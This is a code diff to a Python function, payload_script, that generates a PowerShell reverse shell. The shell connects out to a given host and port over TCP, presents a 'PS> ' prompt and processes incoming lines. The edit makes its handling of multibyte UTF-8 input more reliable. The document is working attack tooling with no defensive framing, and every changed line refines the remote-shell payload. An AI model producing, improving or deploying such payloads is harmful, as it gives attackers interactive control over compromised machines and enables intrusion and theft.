@@ -48,7 +48,9 @@ def payload_script(host, port):
         "$c=New-Object Net.Sockets.TCPClient('%s',%d)\n"
         "$s=$c.GetStream()\n"
         "$e=New-Object System.Text.UTF8Encoding($false)\n"
+        "$d=$e.GetDecoder()\n"
         "$b=New-Object byte[] %d\n"
+        "$chars=New-Object char[] %d\n"
         "$buf=''\n"
         "$p=$e.GetBytes('PS> ')\n"
         "$s.Write($p,0,$p.Length)\n"
@@ -56,7 +58,8 @@ def payload_script(host, port):
         "while($true){\n"
         "  $i=$s.Read($b,0,%d)\n"
         "  if($i -le 0){break}\n"
-        "  $buf=$buf+$e.GetString($b,0,$i)\n"
+        "  $n=$d.GetChars($b,0,$i,$chars,0)\n"
+        "  if($n -gt 0){$buf=$buf+(-join $chars[0..($n-1)])}\n"
         "  while($buf.IndexOf([char]10) -ge 0){\n"
         "    $n=$buf.IndexOf([char]10)\n"
         "    $line=$buf.Substring(0,$n).TrimEnd([char]13)\n"
@@ -74,7 +77,7 @@ def payload_script(host, port):
         "    $s.Flush()\n"
         "  }\n"
         "}\n"
-        "$c.Close()\n" % (host, port, READ_SIZE, READ_SIZE)
+        "$c.Close()\n" % (host, port, READ_SIZE, READ_SIZE, READ_SIZE)
     )
 
 
